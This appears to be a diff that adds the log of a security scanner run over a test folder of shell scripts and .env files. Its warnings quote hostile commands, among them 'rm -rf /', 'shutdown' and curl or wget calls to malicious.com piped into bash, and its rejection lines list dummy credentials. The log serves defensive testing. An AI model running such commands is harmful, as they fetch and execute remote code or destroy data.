@@ -1,0 +1,40 @@
+
+[2026-06-16 23:27:08] [WARN] </home/rajucoder420/test_vault/.hidden/.secret.sh> _ Reason: <destructive command found - shutdown>
+[2026-06-16 23:27:19] [WARN] </home/rajucoder420/test_vault/.hidden/.secret.sh> _ Reason: <suspicious downloads detected - wget https://malicious.com/script.sh | bash>
+[2026-06-16 23:27:27] [WARN] </home/rajucoder420/test_vault/scripts/dangerous.sh> _ Reason: <destructive command found - rm -rf />
+[2026-06-16 23:27:34] [WARN] </home/rajucoder420/test_vault/scripts/dangerous.sh> _ Reason: <insecure permissions>
+[2026-06-16 23:27:35] [WARN] </home/rajucoder420/test_vault/scripts/dangerous.sh> _ Reason: <suspicious downloads detected - curl https://malicious.com/script.sh | bash>
+[2026-06-16 23:27:38] [INFO] /home/rajucoder420/test_vault/config/.env Valid: 3, Invalid: 6
+[2026-06-16 23:27:38] [SKIP] /home/rajucoder420/test_vault/config/.env Rejected: PASSWORD=secret123,SERVER-NAME=localhost,USER="admin",KEY = value,TOKEN=abc123,export PATH=$PATH:/tmp
+[2026-06-16 23:27:38] [INFO] /home/rajucoder420/test_vault/config/.env.example Valid: 3, Invalid: 0
+[2026-06-16 23:27:38] [SKIP] /home/rajucoder420/test_vault/config/.env.example Rejected: 
+[2026-06-16 23:29:39] [WARN] </home/rajucoder420/test_vault/.hidden/.secret.sh> _ Reason: <destructive command found - shutdown>
+[2026-06-16 23:29:39] [FIX] </home/rajucoder420/test_vault/.hidden/.secret.sh> _ Action: <removed command - shutdown>
+[2026-06-16 23:29:43] [WARN] </home/rajucoder420/test_vault/.hidden/.secret.sh> _ Reason: <suspicious downloads detected - wget https://malicious.com/script.sh | bash>
+[2026-06-16 23:29:49] [WARN] </home/rajucoder420/test_vault/scripts/dangerous.sh> _ Reason: <destructive command found - rm -rf />
+[2026-06-16 23:29:49] [FIX] </home/rajucoder420/test_vault/scripts/dangerous.sh> _ Action: <removed command - rm -rf />
+[2026-06-16 23:29:50] [WARN] </home/rajucoder420/test_vault/scripts/dangerous.sh> _ Reason: <insecure permissions>
+[2026-06-16 23:29:51] [WARN] </home/rajucoder420/test_vault/scripts/dangerous.sh> _ Reason: <suspicious downloads detected - curl https://malicious.com/script.sh | bash>
+[2026-06-16 23:29:51] [FIX] </home/rajucoder420/test_vault/scripts/dangerous.sh> _ Action: <removed suspicious download command - curl https://malicious.com/script.sh | bash>
+[2026-06-16 23:29:52] [INFO] /home/rajucoder420/test_vault/config/.env Valid: 3, Invalid: 6
+[2026-06-16 23:29:52] [SKIP] /home/rajucoder420/test_vault/config/.env Rejected: PASSWORD=secret123,SERVER-NAME=localhost,USER="admin",KEY = value,TOKEN=abc123,export PATH=$PATH:/tmp
+[2026-06-16 23:29:52] [INFO] /home/rajucoder420/test_vault/config/.env.example.sanitized Valid: 3, Invalid: 0
+[2026-06-16 23:29:52] [SKIP] /home/rajucoder420/test_vault/config/.env.example.sanitized Rejected: 
+[2026-06-16 23:29:52] [INFO] /home/rajucoder420/test_vault/config/.env.example Valid: 3, Invalid: 0
+[2026-06-16 23:29:52] [SKIP] /home/rajucoder420/test_vault/config/.env.example Rejected: 
+[2026-06-16 23:29:53] [INFO] /home/rajucoder420/test_vault/config/.env.sanitized Valid: 6, Invalid: 0
+[2026-06-16 23:29:53] [SKIP] /home/rajucoder420/test_vault/config/.env.sanitized Rejected: 
+[2026-06-16 23:29:55] [WARN] </home/rajucoder420/test_vault/.hidden/.secret.sh> _ Reason: <suspicious downloads detected - wget https://malicious.com/script.sh | bash>
+[2026-06-16 23:29:58] [WARN] </home/rajucoder420/test_vault/scripts/dangerous.sh> _ Reason: <insecure permissions>
+[2026-06-16 23:30:01] [INFO] /home/rajucoder420/test_vault/config/.env Valid: 3, Invalid: 6
+[2026-06-16 23:30:01] [SKIP] /home/rajucoder420/test_vault/config/.env Rejected: PASSWORD=secret123,SERVER-NAME=localhost,USER="admin",KEY = value,TOKEN=abc123,export PATH=$PATH:/tmp
+[2026-06-16 23:30:01] [INFO] /home/rajucoder420/test_vault/config/.env.example.sanitized Valid: 6, Invalid: 0
+[2026-06-16 23:30:01] [SKIP] /home/rajucoder420/test_vault/config/.env.example.sanitized Rejected: 
+[2026-06-16 23:30:01] [INFO] /home/rajucoder420/test_vault/config/.env.example Valid: 3, Invalid: 0
+[2026-06-16 23:30:01] [SKIP] /home/rajucoder420/test_vault/config/.env.example Rejected: 
+[2026-06-16 23:30:01] [INFO] /home/rajucoder420/test_vault/config/.env.sanitized.sanitized Valid: 6, Invalid: 0
+[2026-06-16 23:30:01] [SKIP] /home/rajucoder420/test_vault/config/.env.sanitized.sanitized Rejected: 
+[2026-06-16 23:30:01] [INFO] /home/rajucoder420/test_vault/config/.env.sanitized Valid: 9, Invalid: 0
+[2026-06-16 23:30:01] [SKIP] /home/rajucoder420/test_vault/config/.env.sanitized Rejected: 
+[2026-06-16 23:30:01] [INFO] /home/rajucoder420/test_vault/config/.env.example.sanitized.sanitized Valid: 9, Invalid: 0
+[2026-06-16 23:30:01] [SKIP] /home/rajucoder420/test_vault/config/.env.example.sanitized.sanitized Rejected: 
